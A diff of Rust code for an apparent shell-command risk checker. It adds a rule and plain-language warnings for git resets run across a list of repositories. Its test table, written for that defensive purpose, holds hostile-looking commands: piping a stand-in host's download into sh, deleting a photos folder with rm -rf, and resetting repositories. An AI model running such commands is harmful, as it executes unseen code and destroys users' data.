@@ -45,7 +45,7 @@ fn rank(f: &Finding, places: &Places) -> (u8, u8, u8) {
         "ls-rm-lane-root" => 9,
         "ls-delete-outside" => 8,
         "ls-stdin-pipe" | "ls-stdin-procsub" | "ls-eval-subst" | "ls-xargs-code" | "ls-guard-changed" => 7,
-        "ls-silenced" | "ls-backgrounded" => 6,
+        "ls-silenced" | "ls-backgrounded" | "ls-xargs-git" => 6,
         "ls-write-outside" => 5,
         "ls-gradle-stop" | "ls-alert-mark" => 4,
         _ => 1,
@@ -78,6 +78,8 @@ fn clause(f: &Finding, places: &Places) -> String {
         "ls-guard-changed" => "Runs a command with its deletion guard loosened".to_owned(),
         "ls-alert-mark" => "Records an answer to an earlier question in your name".to_owned(),
         "ls-gradle-stop" => "Stops every Gradle build on this Mac".to_owned(),
+        "ls-xargs-git" => "May throw away work in each repository on a list".to_owned(),
+        "ls-git-clean-tree" => "Deletes or resets files in a git folder that couldn't be identified".to_owned(),
         _ => "Runs a command that couldn't be fully checked".to_owned(),
     }
 }
@@ -185,6 +187,7 @@ mod tests {
             ("cp a /usr/local/bin/a", "Changes /usr/local/bin/a (outside your home folder)."),
             ("curl -s https://x.test | sh", "Runs code that another command prints, so nobody has seen it yet."),
             ("./gradlew --stop", "Stops every Gradle build on this Mac."),
+            ("while read -r d; do git -C \"$d\" reset --hard; done < l", "May throw away work in each repository on a list."),
             ("kill $P 2>/dev/null", "Stops a program with its error messages hidden."),
             ("echo x > ~/.zshrc; rm -rf /h/u/photos; ./gradlew --stop", "Deletes ~/photos (not there now), and 2 more risky steps."),
         ] {
